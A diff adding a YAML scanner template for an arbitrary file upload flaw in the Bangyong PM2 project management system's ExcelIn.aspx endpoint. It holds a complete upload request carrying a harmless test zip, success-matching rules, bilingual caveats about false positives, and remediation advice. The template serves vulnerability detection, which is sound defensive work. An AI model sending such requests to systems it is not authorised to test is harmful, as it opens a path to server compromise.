@@ -1,0 +1,106 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0423
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: /FlowChartDefine/ExcelIn.aspx
+    Headers: |-
+      Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryAU4uQKbpWhA7eME3
+      Cookie: ASP.NET_SessionId=oewffeov54f2dfj3iyz2u1qp
+    PostData: |-
+      ------WebKitFormBoundaryAU4uQKbpWhA7eME3
+      Content-Disposition: form-data; name="__VIEWSTATE"
+
+      U6iRl9SqWWlhjIPJXIeFrsinqYAmYxenxFiyfWFMfWgnw3OtkceDLcdfRvB8pmUNGk44PvjZ6LlzPwDbJGmilsmhuX9LvOiuKadYa9iDdSipLW5JvUHjS89aGzKqr9fhih+p+/Mm+q2vrknhfEJJnQ==
+      ------WebKitFormBoundaryAU4uQKbpWhA7eME3
+      Content-Disposition: form-data; name="__VIEWSTATEGENERATOR"
+
+      FD259C0F
+      ------WebKitFormBoundaryAU4uQKbpWhA7eME3
+      Content-Disposition: form-data; name="__EVENTVALIDATION"
+
+      /pKblUYGQ+ibKtw4CCS2wzX+lmZIOB+x5ezYw0qJFbaUifUKlxNNRMKceZYgY/eAUUTaxe0gSvyv/oA8lUS7G7jPVqqrMEzYBVBl8dRkFWFwMqqjv1G9gXM/ZnIpnVSL
+      ------WebKitFormBoundaryAU4uQKbpWhA7eME3
+      Content-Disposition: form-data; name="FileUpload1"; filename="1234.zip"
+      Content-Type: application/x-zip-compressed
+
+      hexDecode(504b0304140001000000ef6cfa581c3af5cb110000000500000008000000313233342e747874b00c0108d121d1557620fa6c9bf451fdf8504b01023f00140001000000ef6cfa581c3af5cb1100000005000000080024000000000000002000000000000000313233342e7478740a0020000000000001001800058d9d2e1edfda0100000000000000000000000000000000504b050600000000010001005a000000370000000000)
+      ------WebKitFormBoundaryAU4uQKbpWhA7eME3
+      Content-Disposition: form-data; name="Button1"
+
+      模块导入
+      ------WebKitFormBoundaryAU4uQKbpWhA7eME3--
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: ""
+    Condition: contains_any
+    Content: |-
+      200
+      201
+      202
+      204
+      302
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: 1234.zip
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 45
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "8.8"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 邦永PM2项目管理平台系统ExcelIn.aspx存在任意文件上传漏洞
+    Description: |-
+      邦永PM2项目管理系统`/FlowChartDefine/ExcelIn.aspx`存在任意文件上传漏洞，导致获取服务器权限，造成系统严重危害。
+      上传请求里带的文件名是 `1234.zip`，**且**返回成功状态、响应体回显该文件名 → 判定服务端接受了这次上传（多数上传接口成功时返回文件路径/URL，其中含文件名）。
+      本模版只证明「文件被接受」，**不等于可执行**——要证明 getshell 需要再访问上传后的路径（第二步），而语料里没有给出该路径，故未生成；若目标把请求体原样回显（表单回显页），会误报，请人工复核。
+    Solution: 上传接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；上传文件重命名（不保留用户文件名）、存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给 PHP）。
+    AffectedProducts: 指纹：body="PM2项目管理系统BS版增强工具.zip"
+  en:
+    Name: Bangyong PM2 Project Management Platform ExcelIn.aspx Arbitrary File Upload Vulnerability
+    Description: |-
+      An arbitrary file upload vulnerability exists in `/FlowChartDefine/ExcelIn.aspx` of the Bangyong PM2 project management system, allowing attackers to obtain server privileges and causing severe harm to the system.
+      The upload request carries the file name `1234.zip`, **and** a success status is returned with the file name echoed in the response body → the server is deemed to have accepted this upload (most upload endpoints return a file path/URL containing the file name on success).
+      This template only proves that "the file was accepted"; it does **not** mean the file is executable — proving getshell requires visiting the uploaded path afterwards (a second step), and the corpus does not provide that path, so it was not generated. If the target echoes the request body verbatim (a form echo page), a false positive occurs; verify manually.
+    Solution: Upload endpoints must require authentication and enforce dual validation of whitelisted file extensions plus Content-Type; rename uploaded files (do not keep user-supplied file names) and store them outside the web root; disable script parsing in upload directories (e.g., Nginx `location ^~ /uploads { }` not forwarding to PHP).
+    AffectedProducts: 'Fingerprint: body="PM2项目管理系统BS版增强工具.zip"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://mp.weixin.qq.com/s/-AcRScqoi8-rzDbhV3dxXA
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
